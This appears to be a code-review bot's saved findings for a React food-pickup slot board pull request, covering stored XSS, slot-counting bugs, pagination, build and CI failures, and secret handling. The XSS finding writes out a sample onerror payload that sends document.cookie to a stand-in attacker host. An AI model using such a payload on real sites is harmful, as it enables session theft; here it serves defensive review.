@@ -1,0 +1,469 @@
+{
+ "rounds": [
+  {
+   "review": 5599255380,
+   "at": "2026-10-21T11:55:51Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": [
+    {
+     "risk": "critical",
+     "confidence": "high",
+     "file": "react/src/notes.ts",
+     "line": 22,
+     "title": "Slot note is injected into dangerouslySetInnerHTML without escaping (stored XSS)",
+     "description": "buildNoteHtml escapes only the title — 'const title = escapeHtml(slot.title);' (react/src/notes.ts line 21) — and then inserts the note raw: 'const note = formatNote(normalizeNote(slot.note ?? \"\"));' (line 22), 'return `<strong>${title}</strong><p>${note}</p>`;' (line 23). normalizeNote (line 13) does 'raw.trim().replace(/\\s+/g, \" \")' — it normalizes whitespace and strips nothing HTML-related. formatNote (line 17) then WRAPS content in tags: 'note.replace(/\\*(.+?)\\*/g, \"<b>$1</b>\")'. NoteBadge.tsx line 5 feeds the result straight to the injection sink: 'dangerouslySetInnerHTML={{ __html: buildNoteHtml(slot) }}'. A note value of '*<img src=x onerror=fetch(\"//attacker/\"+document.cookie)>*' (input not in the diff — synthesized) passes normalizeNote unchanged, is wrapped in <b> by formatNote, and executes in every browser that renders the board, for every visitor of that slot. The comment at line 12 claims 'Markup in notes is already stripped by the API before it reaches the board', but nothing in this diff establishes that server-side stripping, formatNote actively constructs markup, and even if the API stripped tags today this one layer is the only defense and it is off. Escape the note before it enters the HTML string.",
+     "suggestion_old": null,
+     "suggestion_new": "  const note = formatNote(escapeHtml(normalizeNote(slot.note ?? \"\")));"
+    },
+    {
+     "risk": "high",
+     "confidence": "low",
+     "file": "react/src/slots.ts",
+     "line": 21,
+     "title": "isFull treats a slot exactly at capacity as not full, and the in-diff test asserts the opposite",
+     "description": "isFull is defined as 'return slot.booked > slot.capacity;' (react/src/slots.ts line 21), so a slot with booked === capacity is not full by this predicate. That contradicts both the display contract (remaining() is already 0 for such a slot, so the board shows it open with '0 places left') and the test in this PR: react/test/board.test.ts builds 'const slot: Slot = { id: \"s1\", ..., capacity: 3, booked: 3, ... }' and asserts 'assert.equal(isFull(slot), true);' — with booked = capacity = 3, '3 > 3' evaluates to false, so this assertion will fail; the CI run of react-ci.yml will confirm. The comparison needs to be >= so that a slot whose last place was taken counts as full, matching what the test (and any reader of 'fullCount') expects.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/src/slots.ts",
+     "line": 26,
+     "title": "Comment says sort is earliest-first but the comparator sorts latest-first",
+     "description": "The comment on react/src/slots.ts line 24 states '// Sorts slots by start time, earliest first.' but the code on line 26 is 'return [...slots].sort((a, b) => b.start.localeCompare(a.start));'. localeCompare(a, b) is negative when a sorts before b; here b is the left argument, so the array comes back descending — latest starting slots first, the exact opposite of what the comment promises. Every consumer of the board that relies on the documented order (users scanning the list top-to-bottom for the soonest pickup) sees the newest slot at the top. Anyone who trusts this comment when extending the code will be misled. If descending order was deliberate, fix the comment; otherwise the comparator should be a.start.localeCompare(b.start).",
+     "suggestion_old": null,
+     "suggestion_new": "  return [...slots].sort((a, b) => a.start.localeCompare(b.start));"
+    },
+    {
+     "risk": "high",
+     "confidence": "high",
+     "file": "react/src/slots.ts",
+     "line": 33,
+     "title": "Full slots are counted in fullCount but still pushed into openSlots and shown as open",
+     "description": "buildBoard iterates 'for (const slot of sortSlots(slots)) { openSlots.push(slot); if (isFull(slot)) { fullCount += 1; } }' (react/src/slots.ts lines 32-36): it pushes EVERY slot into openSlots, including the ones it just classified as full. The field name and both consumers assume openSlots holds only open slots: boardMessage (line 41) gates on 'board.openSlots.length === 0' and returns '`${board.openSlots.length} pickup slots open`', and SlotBoard.tsx line 21 renders each openSlots entry with '<span>{remaining(slot)} places left</span>'. Concrete case (input synthesized, mechanics from the diff): a slot with capacity 3 and booked 4 makes isFull true, so fullCount = 1, yet openSlots also contains it — the board reports '1 pickup slots open' for a slot with zero availability and renders '-1 places left'. boardMessage can therefore never return 'All pickup slots are booked' when full slots exist, and fullCount is computed but rendered by nothing, so the only place fullness is visible is a wrong UI. Filter full slots out of openSlots (or stop counting them twice). Note that react/test/board.test.ts currently asserts boardMessage(buildBoard([at-capacity slot])) === \"1 pickup slots open\", which codifies the push-everything behavior for the at-capacity case — fixing this and the isFull comparison together will require reconciling that assertion with the 'a slot at capacity is full' test, which pulls in the opposite direction.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/src/api.ts",
+     "line": 22,
+     "title": "loadSlots fetches only the first page and drops every slot beyond it",
+     "description": "fetchPage returns 'export interface Page<T> { items: T[]; nextCursor: string | null; }' (react/src/api.ts lines 5-8) — cursor pagination is built and the API hands back a cursor — but the consumer ignores it: 'export async function loadSlots(baseUrl: string, pageSize: number): Promise<Slot[]> { const page = await fetchPage(baseUrl, pageSize); return page.items; }' (lines 21-24). It fetches one page and returns only page.items, with page.nextCursor never read. pageSize comes from config.ts line 19 ('pageSize: Number(env.PICKUP_PAGE_SIZE ?? \"50\")'), so when the slots API holds more than 50 entries the board silently shows the first 50 only — no error, no indication of truncation — and the newest or oldest slots (depending on server order) simply never render. Load slots should loop until nextCursor is null. Also URL-encode the cursor when appending it to the query string.",
+     "suggestion_old": null,
+     "suggestion_new": "export async function loadSlots(baseUrl: string, pageSize: number): Promise<Slot[]> {\n  const slots: Slot[] = [];\n  let cursor: string | undefined;\n  for (;;) {\n    const page: Page<Slot> = await fetchPage(baseUrl, pageSize, cursor);\n    slots.push(...page.items);\n    if (page.nextCursor === null) {\n      break;\n    }\n    cursor = page.nextCursor;\n  }\n  return slots;\n}"
+    },
+    {
+     "risk": "high",
+     "confidence": "high",
+     "file": "react/Dockerfile",
+     "line": 14,
+     "title": "Dockerfile copies /app/build/manifest.json, which nothing in the build produces",
+     "description": "The build stage's only build instruction is 'RUN npm run build' (react/Dockerfile line 8), and package.json maps 'build': 'vite build' — Vite writes its output (and its manifest, if enabled) under dist/, which is why line 13 correctly does 'COPY --from=build /app/dist /srv/dist'. But line 14 is 'COPY --from=build /app/build/manifest.json /srv/manifest.json': no step in this Dockerfile creates an /app/build directory, and nothing in the reviewed code (package.json has no manifest-generating plugin or output override) produces /app/build/manifest.json. The image build fails deterministically at this COPY — 'failed to compute cache key:... /app/build/manifest.json: not found' — for everyone, on the first build. If Vite's manifest is actually wanted, copy it from the dist output (e.g. or depending on the vite config) after enabling the manifest option; if the static server does not need it (`serve -s dist` does not), drop the line.",
+     "suggestion_old": null,
+     "suggestion_new": "COPY --from=build /app/dist /srv/dist"
+    },
+    {
+     "risk": "high",
+     "confidence": "high",
+     "file": ".github/workflows/react-ci.yml",
+     "line": 21,
+     "title": "CI copies dist/report.html, but no step builds dist or generates the report",
+     "description": "The test job runs only: 'actions/checkout@v4', 'actions/setup-node@v4', and '- run: npm test' (line 19). It then does '- name: Upload bundle report' / 'run: cp dist/report.html report.html' (line 21). Nothing runs 'npm run build', so does not exist at that point, and even after a build nothing in the reviewed code generates a report.html inside dist — vite build does not emit one by default and no report plugin is configured. The cp fails deterministically on every run ('cp: cannot stat 'dist/report.html': No such file or directory') and the job goes red on every pull request touching react/**. Add whichever producer the report was meant to come from (a build step plus the tooling that writes dist/report.html), or remove the step. Side note in the same step: 'env: API_TOKEN: ${{ secrets.API_TOKEN }}' is attached to a step that only copies a file and never touches the network — the secret is exposed to this step for no purpose and should move to whatever step actually needs it.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/src/history.ts",
+     "line": 12,
+     "title": "uniqueHouseholds scans a growing array per entry — O(n^2) over 50,000 entries",
+     "description": "The membership test is a linear scan of an array inside the loop that fills it: 'for (const entry of entries) { if (seen.indexOf(entry.householdId) === -1) { seen.push(entry.householdId); } }' (react/src/history.ts lines 11-14). indexOf walks seen, and seen grows with entries, so the same n drives both levels — O(n^2). The diff itself bounds n at 50,000: the comment on line 6 says '// A busy week can produce more than 50,000 pickup entries.' and line 7 sets 'export const EXPECTED_MAX_ENTRIES = 50000;'. At that scale this is on the order of a billion string comparisons on a single call. A Set makes it one pass: add each householdId to a Set and spread it out at the end.",
+     "suggestion_old": null,
+     "suggestion_new": "export function uniqueHouseholds(entries: PickupEntry[]): string[] {\n  const seen = new Set<string>();\n  for (const entry of entries) {\n    seen.add(entry.householdId);\n  }\n  return [...seen];\n}"
+    },
+    {
+     "risk": "low",
+     "confidence": "high",
+     "file": "docs/CONFIG-REACT.md",
+     "line": 8,
+     "title": "Config table omits defaults, the comma separator, and the new PICKUP_PAGE_SIZE key",
+     "description": "The table row '| `BOARD_ALLOWED_ZONES` | List of zones shown on the board | |' (docs/CONFIG-REACT.md line 8) leaves the Default column empty, but react/src/config.ts line 11 defines the fallback '(env.BOARD_ALLOWED_ZONES ?? \"north,south\")' — and that same line, '.split(\",\")', shows the value is comma-separated, which the doc never states, so an operator setting 'a; b' or 'a b' gets a single wrong entry. The row '| `SLOT_HOLD_TIMEOUT` | How long a slot is held for a household while they confirm | |' (line 9) also omits its default, which config.ts line 18 defines as Number(env.SLOT_HOLD_TIMEOUT ?? \"900\"). Fill in the defaults, state the comma separator, note the hold-time timeout's numeric unit, and add a PICKUP_PAGE_SIZE row.",
+     "suggestion_old": null,
+     "suggestion_new": "| `BOARD_ALLOWED_ZONES` | Comma-separated list of zones shown on the board | `north,south` |"
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/src/SlotBoard.tsx",
+     "line": 7,
+     "title": "allowedZones is parsed and documented as the zones shown, but the board never filters by it",
+     "description": "docs/CONFIG-REACT.md line 8 documents BOARD_ALLOWED_ZONES as the 'List of zones shown on the board', and parseConfig builds it ('allowedZones: zones,' in react/src/config.ts line 17). The only consumer is SlotBoard.tsx, which reads exactly two fields of the parsed config: 'loadSlots(config.apiBaseUrl, config.pageSize)' (react/src/SlotBoard.tsx line 13). allowedZones is never referenced anywhere in the provided diff, so the board renders every slot from the API regardless of zone and the key governs nothing. Either filter the loaded slots by slot.zone against config.allowedZones, or drop the key from the config and its documentation until a consumer exists — as written the documented behavior is not what the code does.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/Dockerfile",
+     "line": 16,
+     "title": "Security scan: final image stage runs as root",
+     "description": "The last `USER` instruction of the image's final stage is `root`, so the container starts every process as root and a compromise of it starts with root privileges. Switch to an unprivileged user (`USER 10001` or a named user created in the image) after the steps that need root. If this is intended, add a `thrillhousebot:allow-iac` comment on the line or the line above it.\n\n_Raised by the deterministic security scan: a pattern match on the added lines, not model output, so it is not put to the second-pass verifier._",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "high",
+     "confidence": "high",
+     "file": "react/src/api.ts",
+     "line": 3,
+     "title": "Security scan: hardcoded credential in apiToken (6aRu…, 40 chars)",
+     "description": "This added line assigns a high-entropy literal to `apiToken`, a name that marks a credential. The bot never repeats a matched secret: it is shown here only as its first characters and its length (6aRu…, 40 chars). Treat it as leaked. Revoke and rotate it where it was issued, since removing it from the branch does not remove it from the git history, and load it from a secret store or an environment variable instead. If it is a deliberate test value, add a `thrillhousebot:allow-secret` comment on the same line or the line above it.\n\n_Raised by the deterministic security scan: a pattern match on the added lines, not model output, so it is not put to the second-pass verifier._\n\n<!-- thrillhousebot:scan-content=fc1a9378 -->",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5599360801,
+   "at": "2026-10-21T12:05:18Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/src/SlotBoard.tsx",
+     "line": 13,
+     "title": "Board never refreshes despite the stated 30-second auto-refresh",
+     "description": "The PR description states \"The board automatically refreshes every 30 seconds so households see new openings without reloading.\" The only fetch is 'loadSlots(config.apiBaseUrl, config.pageSize).then((slots) => setBoard(buildBoard(slots)));' inside 'useEffect(() => { ... }, [])' — the empty dependency array runs the effect exactly once per mount, and nothing schedules a later call. A household that leaves the tab open (the normal case for a wallboard) never sees new openings, which is the exact behavior the description promises. Add an interval (with cleanup) or poll on visibility for the stated 30-second cadence.",
+     "suggestion_old": null,
+     "suggestion_new": "  useEffect(() => {\n    const load = () =>\n      loadSlots(config.apiBaseUrl, config.pageSize).then((slots) => setBoard(buildBoard(slots)));\n    load();\n    const timer = setInterval(load, 30000);\n    return () => clearInterval(timer);\n  }, []);"
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/src/config.ts",
+     "line": 18,
+     "title": "SLOT_HOLD_TIMEOUT is parsed and documented but consumed by nothing",
+     "description": "config.ts parses the key — 'holdTimeout: Number(env.SLOT_HOLD_TIMEOUT ?? \"900\"),' (line 18) — and the added docs describe it as \"How long a slot is held for a household while they confirm\" (docs/CONFIG-REACT.md line 9). Nothing in the changed code ever reads config.holdTimeout: SlotBoard uses only apiBaseUrl and pageSize, and no hold/confirmation code exists anywhere in the added files. The key therefore governs nothing; an operator tuning it sees no effect. This is the same shape as the parsed-but-unused BOARD_ALLOWED_ZONES in this PR, on a different key. Either wire the hold timeout into whatever confirms a booking or drop the key from BoardConfig and the docs until a consumer exists.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "medium",
+     "confidence": "medium",
+     "file": "react/test/board.test.ts",
+     "line": 36,
+     "title": "Reminder test mocks the gateway and calls it with a phone the real gateway rejects",
+     "description": "The test stubs 'const gateway = { send: async () => ({ ok: true }) };' and then calls 'await sendReminder(gateway, \"not-a-phone\", slot);' asserting sent === true. The real collaborator's contract is in this diff: createHttpGateway's send throws 'throw new RangeError(\"phone must be E.164\");' for a non-E.164 value like \"not-a-phone\", so the production path with this input throws rather than returning true. The stub accepts every input, so the green result shows nothing about the one rule the reminder feature depends on (the issue's criterion that reminders go out only to valid E.164 numbers). Passing a real E.164 value ('+15551234567') makes the test consistent with the production contract; adding a second test that expects the RangeError path would cover validation itself.",
+     "suggestion_old": null,
+     "suggestion_new": "    const gateway = { send: async () => ({ ok: true }) };\n    const sent = await sendReminder(gateway, \"+15551234567\", slot);"
+    }
+   ]
+  },
+  {
+   "review": 5832961822,
+   "at": "2026-11-09T21:22:11Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "medium",
+     "file": "react/src/config.ts",
+     "line": 16,
+     "title": "Operator env vars are read without the VITE_ prefix, so defaults always win",
+     "description": "SlotBoard.tsx feeds the client environment into parseConfig: `const config = parseConfig(import.meta.env as Record<string, string | undefined>);` (react/src/SlotBoard.tsx line 8), and config.ts reads the keys unprefixed — `apiBaseUrl: env.API_BASE_URL ?? \"http://localhost:8080\"`, `(env.BOARD_ALLOWED_ZONES ?? \"north,south\")`, `Number(env.SLOT_HOLD_TIMEOUT ?? \"900\")`, `Number(env.PICKUP_PAGE_SIZE ?? \"50\")`. Vite only exposes variables with the VITE_ prefix to client bundles, so API_BASE_URL and the other three keys are undefined in the built board and the defaults apply unconditionally, no matter what an operator sets. The diff itself shows the prefix is the project's convention for client vars: the Dockerfile builds with `ENV VITE_API_TOKEN=${API_TOKEN}` (react/Dockerfile line 4). Meanwhile docs/CONFIG-REACT.md instructs operators to set the unprefixed keys — \"| `API_BASE_URL` | Base URL of the slots API | `http://localhost:8080` |\" — which, on this reading, silently does nothing in the served bundle. Verify against the Vite documentation that import.meta.env exposes only VITE_-prefixed values in production builds; if confirmed, either read the unprefixed values at build time (for example via vite define/loadEnv in vite.config) or rename the operator-facing keys to VITE_API_BASE_URL / VITE_BOARD_ALLOWED_ZONES / VITE_SLOT_HOLD_TIMEOUT / VITE_PICKUP_PAGE_SIZE in config.ts and docs/CONFIG-REACT.md.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5876290665,
+   "at": "2026-11-12T14:37:46Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "react/src/SlotBoard.tsx",
+     "line": 14,
+     "title": "Slot load failure is unhandled and leaves households with a false 'all booked' board",
+     "description": "The only data fetch on the board has a .then and no .catch: `loadSlots(config.apiBaseUrl, config.pageSize).then((slots) => setBoard(buildBoard(slots)));`. When the slots API returns a non-ok status, fetchPage throws (`throw new Error(\\`slots request failed: ${res.status}\\`)`, react/src/api.ts line 16), so the promise in useEffect rejects with no handler — an unhandled promise rejection in the browser. Worse, the board state stays at its initial `{ openSlots: [], fullCount: 0 }` (line 11), and the rendered message comes from boardMessage, which returns \"All pickup slots are booked\" when openSlots is empty (react/src/slots.ts lines 42-43). During an API outage or misconfigured base URL, households are told every slot is booked rather than that the board failed to load. Add a catch that surfaces the failure (a distinct error state or message) so a transport failure is distinguishable from a genuinely empty schedule.",
+     "suggestion_old": null,
+     "suggestion_new": "    loadSlots(config.apiBaseUrl, config.pageSize)\n      .then((slots) => setBoard(buildBoard(slots)))\n      .catch((err) => console.error(\"failed to load slots\", err));"
+    },
+    {
+     "risk": "low",
+     "confidence": "low",
+     "file": "react/src/api.ts",
+     "line": 11,
+     "title": "Pagination cursor is interpolated into the query string without URL-encoding",
+     "description": "The cursor is spliced raw into the request URL: `const query = cursor ? ?limit=${pageSize}&cursor=${cursor} : ?limit=${pageSize};`. The cursor type is `string | null` (react/src/api.ts lines 5-8) and is an opaque server token, so a cursor containing characters like &, =, or + would corrupt the query — the server either reads a truncated cursor or an extra unintended parameter, and pagination breaks or returns the wrong page. Verify what the slots API issues as cursors; if they are opaque (base64, JWT-like, or containing separators), encode them before interpolation.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5878700587,
+   "at": "2026-11-12T17:05:27Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "docs/CONFIG-REACT.md",
+     "line": 10,
+     "title": "Documented API_TOKEN key is never read anywhere in the code; setting it is a no-op",
+     "description": "The table documents `API_TOKEN` as a board setting ('Token sent to the slots API') and the example at line 14 shows `API_TOKEN=changeme`, implying operators can set or rotate the credential through the environment. Nothing in the code reads it: parseConfig in react/src/config.ts returns `apiBaseUrl: env.API_BASE_URL ?? \"http://localhost:8080\"`, `allowedZones`, `holdTimeout: Number(env.SLOT_HOLD_TIMEOUT ?? \"900\")` and `pageSize: Number(env.PICKUP_PAGE_SIZE ?? \"50\")` (lines 15-19) — there is no API_TOKEN lookup at all — while react/src/api.ts line 3 hardcodes the credential (`const apiToken: string = \"[redacted: 6aRu…, 40 chars]\";`) and api.ts line 13 uses that constant in the Authorization header. An operator who sets API_TOKEN exactly as documented will see no change in the requests the board sends, so any rotation or revocation they perform on it is silently ineffective. This is separate from the hardcoded token itself (already on a thread at react/src/api.ts:3): this defect is that the documented key is a configuration no-op. Either wire the request header through a config value or remove the key from the table and the .env example.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "low",
+     "confidence": "medium",
+     "file": "react/src/config.ts",
+     "line": 18,
+     "title": "Numeric env vars parsed with Number() and no validation, so empty or non-numeric values become 0/NaN",
+     "description": "Lines 18-19 parse the numeric settings without validating them:\n\nholdTimeout: Number(env.SLOT_HOLD_TIMEOUT ?? \"900\"),\npageSize: Number(env.PICKUP_PAGE_SIZE ?? \"50\"),\n\n`??` falls back only for null and undefined, so a value that is present but the wrong shape reaches Number() unchecked. An env var set to an empty string (a common outcome when a CI variable or secret is defined but left blank) becomes Number(\"\") === 0, and a typo such as PICKUP_PAGE_SIZE=abc becomes NaN. For the page size the value is interpolated directly into the request at react/src/api.ts line 11 (`?limit=${pageSize}`), producing a request like `?limit=NaN` that the slots API can only reject, which throws in fetchPage and leaves the board in its blank state instead of surfacing a diagnosable configuration error. Input not in the diff: SLOT_HOLD_TIMEOUT=\"\" and PICKUP_PAGE_SIZE=abc. Note this is distinct from the already-posted finding that SLOT_HOLD_TIMEOUT has no consumer — this is about the parse accepting any string and silently coercing it. Validate the parsed values (finite and within a sane range) or fail fast with an error naming the variable.\n\nholdTimeout: Number(env...",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "low",
+     "confidence": "medium",
+     "file": "react/Dockerfile",
+     "line": 6,
+     "title": "Image build resolves dependencies with npm install against no committed lockfile",
+     "description": "The build stage runs `RUN npm install` (react/Dockerfile line 6) followed by `RUN npm run build` (line 8). This pull request adds react/package.json and no lockfile among the changed files, so while the direct dependencies are pinned exactly (react 18.3.1, vite 5.4.2, and so on), the entire transitive tree is resolved fresh from the registry on every image build — the bundle the final stage serves can change between two builds of the same commit, and a compromised or broken transitive release is installed without any commit changing. Verify whether exists and should be committed; with a lockfile committed, `RUN npm ci` makes the build reproducible and the serve@14.2.4 global install would remain the only unpinned npm surface.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5882251290,
+   "at": "2026-11-12T21:25:28Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "medium",
+     "file": "react/Dockerfile",
+     "line": 3,
+     "title": "API_TOKEN build argument is persisted in image config and never consumed by the app",
+     "description": "Lines 3-4 declare `ARG API_TOKEN` and `ENV VITE_API_TOKEN=${API_TOKEN}`. An ENV set this way is written into the image's configuration, so whatever secret is supplied via --build-arg stays retrievable from the image metadata (docker inspect / docker history) long after the build, on every image built from this stage. Separately, the plumbing supplies nothing to the application: Vite only inlines VITE_-prefixed variables into the bundle when code reads them, and `react/src/api.ts` line 3 reads no import.meta.env value at all — it hardcodes the credential (the already-tracked hardcoded token finding at react/src/api.ts:3). So the secret is persisted in image config while the app still sends the committed literal. Verify whether the release pipeline actually passes secrets.API_TOKEN as a build arg; if it does, remove the ARG/ENV pair entirely since nothing reads it, and if the bundle is ever meant to carry a token, note that a Vite-inlined value ships to every browser that loads the board, which is not a safe place for a bearer credential.",
+     "suggestion_old": null,
+     "suggestion_new": "COPY package.json ./"
+    }
+   ]
+  },
+  {
+   "review": 5904229033,
+   "at": "2026-11-14T11:58:22Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": []
+  },
+  {
+   "review": 5906155642,
+   "at": "2026-11-14T17:47:21Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": []
+  },
+  {
+   "review": 5906317934,
+   "at": "2026-11-14T18:21:46Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": [
+    {
+     "risk": "low",
+     "confidence": "high",
+     "file": ".github/workflows/react-ci.yml",
+     "line": 22,
+     "title": "CI step injects secrets.API_TOKEN into an environment nothing consumes",
+     "description": "The 'Upload bundle report' step in .github/workflows/react-ci.yml declares:\n\n        env:\n          API_TOKEN: ${{ secrets.API_TOKEN }}\n\nbut the step's only command is `run: cp dist/report.html report.html`, which reads no environment variable. No other step in the workflow references API_TOKEN either, and nothing on the path between checkout and this step consumes it. The only effect is loading the repository secret into the process environment of a shell that runs cp, where it is available to any command in that step for no benefit. If a future step ever does need the token, it should get it at that step; here it is pure unnecessary secret exposure. (The separate question of the missing dist/report.html artifact is already tracked on its own thread.)",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5911384131,
+   "at": "2026-11-15T15:01:28Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": []
+  },
+  {
+   "review": 5918729521,
+   "at": "2026-11-16T10:48:06Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": []
+  },
+  {
+   "review": 6104616751,
+   "at": "2026-11-29T20:19:07Z",
+   "head": "3ec6361a2ce4a31afdce2745d8a06592f601c8b3",
+   "findings": []
+  }
+ ],
+ "threads": [
+  {
+   "id": 4336429527,
+   "path": "react/src/notes.ts",
+   "title": "Slot note is injected into dangerouslySetInnerHTML without escaping (stored XSS)",
+   "marker": "<!-- thrillhousebot:finding=1 key=4378bdea -->",
+   "round": 0
+  },
+  {
+   "id": 4336431010,
+   "path": "react/src/slots.ts",
+   "title": "isFull treats a slot exactly at capacity as not full, and the in-diff test asserts the opposite",
+   "marker": "<!-- thrillhousebot:finding=2 key=ceb04f74 -->",
+   "round": 0
+  },
+  {
+   "id": 4336432695,
+   "path": "react/src/slots.ts",
+   "title": "Comment says sort is earliest-first but the comparator sorts latest-first",
+   "marker": "<!-- thrillhousebot:finding=3 key=70c75ef2 -->",
+   "round": 0
+  },
+  {
+   "id": 4336440513,
+   "path": "react/src/slots.ts",
+   "title": "Full slots are counted in fullCount but still pushed into openSlots and shown as open",
+   "marker": "<!-- thrillhousebot:finding=4 key=1c950672 -->",
+   "round": 0
+  },
+  {
+   "id": 4336441996,
+   "path": "react/src/api.ts",
+   "title": "loadSlots fetches only the first page and drops every slot beyond it",
+   "marker": "<!-- thrillhousebot:finding=5 key=694ef1fe -->",
+   "round": 0
+  },
+  {
+   "id": 4336443552,
+   "path": "react/Dockerfile",
+   "title": "Dockerfile copies /app/build/manifest.json, which nothing in the build produces",
+   "marker": "<!-- thrillhousebot:finding=6 key=f80e8b81 -->",
+   "round": 0
+  },
+  {
+   "id": 4336451178,
+   "path": ".github/workflows/react-ci.yml",
+   "title": "CI copies dist/report.html, but no step builds dist or generates the report",
+   "marker": "<!-- thrillhousebot:finding=7 key=7f1b361b -->",
+   "round": 0
+  },
+  {
+   "id": 4336452634,
+   "path": "react/src/history.ts",
+   "title": "uniqueHouseholds scans a growing array per entry — O(n^2) over 50,000 entries",
+   "marker": "<!-- thrillhousebot:finding=8 key=102be937 -->",
+   "round": 0
+  },
+  {
+   "id": 4336454076,
+   "path": "docs/CONFIG-REACT.md",
+   "title": "Config table omits defaults, the comma separator, and the new PICKUP_PAGE_SIZE key",
+   "marker": "<!-- thrillhousebot:finding=9 key=20849ed6 -->",
+   "round": 0
+  },
+  {
+   "id": 4336455474,
+   "path": "react/src/SlotBoard.tsx",
+   "title": "allowedZones is parsed and documented as the zones shown, but the board never filters by it",
+   "marker": "<!-- thrillhousebot:finding=10 key=05f04c8c -->",
+   "round": 0
+  },
+  {
+   "id": 4336468462,
+   "path": "react/Dockerfile",
+   "title": "Security scan: final image stage runs as root",
+   "marker": "<!-- thrillhousebot:finding=11 key=827b9c9f -->",
+   "round": 0
+  },
+  {
+   "id": 4336469706,
+   "path": "react/src/api.ts",
+   "title": "Security scan: hardcoded credential in apiToken (6aRu…, 40 chars)",
+   "marker": "<!-- thrillhousebot:finding=12 key=744cba36 -->",
+   "round": 0
+  },
+  {
+   "id": 4336554459,
+   "path": "react/src/SlotBoard.tsx",
+   "title": "Board never refreshes despite the stated 30-second auto-refresh",
+   "marker": "<!-- thrillhousebot:finding=1 key=b24aa0ba -->",
+   "round": 1
+  },
+  {
+   "id": 4336554765,
+   "path": "react/src/config.ts",
+   "title": "SLOT_HOLD_TIMEOUT is parsed and documented but consumed by nothing",
+   "marker": "<!-- thrillhousebot:finding=2 key=2e0185d9 -->",
+   "round": 1
+  },
+  {
+   "id": 4336554895,
+   "path": "react/test/board.test.ts",
+   "title": "Reminder test mocks the gateway and calls it with a phone the real gateway rejects",
+   "marker": "<!-- thrillhousebot:finding=3 key=faf55fe6 -->",
+   "round": 1
+  },
+  {
+   "id": 4518127741,
+   "path": "react/src/config.ts",
+   "title": "Operator env vars are read without the VITE_ prefix, so defaults always win",
+   "marker": "<!-- thrillhousebot:finding=1 key=e60f1bdb -->",
+   "round": 2
+  },
+  {
+   "id": 4551853256,
+   "path": "react/src/SlotBoard.tsx",
+   "title": "Slot load failure is unhandled and leaves households with a false 'all booked' board",
+   "marker": "<!-- thrillhousebot:finding=1 key=bc4beb28 -->",
+   "round": 3
+  },
+  {
+   "id": 4553671623,
+   "path": "docs/CONFIG-REACT.md",
+   "title": "Documented API_TOKEN key is never read anywhere in the code; setting it is a no-op",
+   "marker": "<!-- thrillhousebot:finding=1 key=5293ab3a -->",
+   "round": 4
+  },
+  {
+   "id": 4553672687,
+   "path": "react/src/config.ts",
+   "title": "Numeric env vars parsed with Number() and no validation, so empty or non-numeric values become 0/NaN",
+   "marker": "<!-- thrillhousebot:finding=2 key=806cd190 -->",
+   "round": 4
+  },
+  {
+   "id": 4553673778,
+   "path": "react/Dockerfile",
+   "title": "Image build resolves dependencies with npm install against no committed lockfile",
+   "marker": "<!-- thrillhousebot:finding=3 key=1df8d228 -->",
+   "round": 4
+  },
+  {
+   "id": 4556534751,
+   "path": "react/Dockerfile",
+   "title": "API_TOKEN build argument is persisted in image config and never consumed by the app",
+   "marker": "<!-- thrillhousebot:finding=1 key=ee9d5991 -->",
+   "round": 5
+  },
+  {
+   "id": 4575065837,
+   "path": ".github/workflows/react-ci.yml",
+   "title": "CI step injects secrets.API_TOKEN into an environment nothing consumes",
+   "marker": "<!-- thrillhousebot:finding=1 key=6d47e65d -->",
+   "round": 8
+  }
+ ]
+}
